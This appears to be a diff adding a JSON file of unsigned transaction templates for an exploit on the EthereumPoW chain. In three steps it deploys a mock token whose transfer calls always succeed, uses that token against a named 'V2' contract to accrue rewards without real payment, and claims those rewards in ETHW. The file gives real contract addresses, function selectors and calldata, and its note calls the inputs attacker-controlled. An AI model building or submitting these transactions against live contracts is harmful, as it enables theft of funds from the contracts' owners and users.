@@ -1,0 +1,32 @@
+{
+  "note": "Unsigned templates only. No private keys, no signed transactions. Chain id 10001 (EthereumPoW). Inputs are attacker-controlled; deploy MockTokenFresh from src/ first.",
+  "chain_id": 10001,
+  "txs": [
+    {
+      "step": 1,
+      "description": "Deploy MockTokenFresh (transferFrom/transfer return true; balanceOf(V2)=0). Creation bytecode = compiled artifact src/MockTokenFresh.sol:MockTokenFresh (bytecode field; compile locally with forge build).",
+      "to": null,
+      "data": "<MockTokenFresh creation bytecode>",
+      "value_wei": 0,
+      "gas_template": "~200000"
+    },
+    {
+      "step": 2,
+      "description": "Call V2 selector 0x90062da5(MockTokenFresh, 100e18, address(0)) from an EOA (tx.origin must equal msg.sender). Pays 100 FLIP gross (99.9 net) and calls E124.updateReward(caller) at losing timestamp residues {0,2,4,6,8,9}.",
+      "to": "0x877929914e9854066FC4f1d4B1db2f8b029FeB79",
+      "selector": "0x90062da5",
+      "data_template": "0x90062da5<MOCK_ADDRESS_LEFT_PADDED>0000000000000000000000000000000000000000000000056bc75e2d631000000000000000000000000000000000000000000000000000000000000000000000",
+      "value_wei": 0,
+      "gas_template": "~221000"
+    },
+    {
+      "step": 3,
+      "description": "If losing residue accrued reward, call E124.claimReward() from the same EOA (pays rewards[msg.sender] in ETHW).",
+      "to": "0xE124E2f50CdCcccEe8Ec30eF9408Ab6638cB1F9c",
+      "selector": "0xb88a802f",
+      "data_template": "0xb88a802f",
+      "value_wei": 0,
+      "gas_template": "~60100"
+    }
+  ]
+}
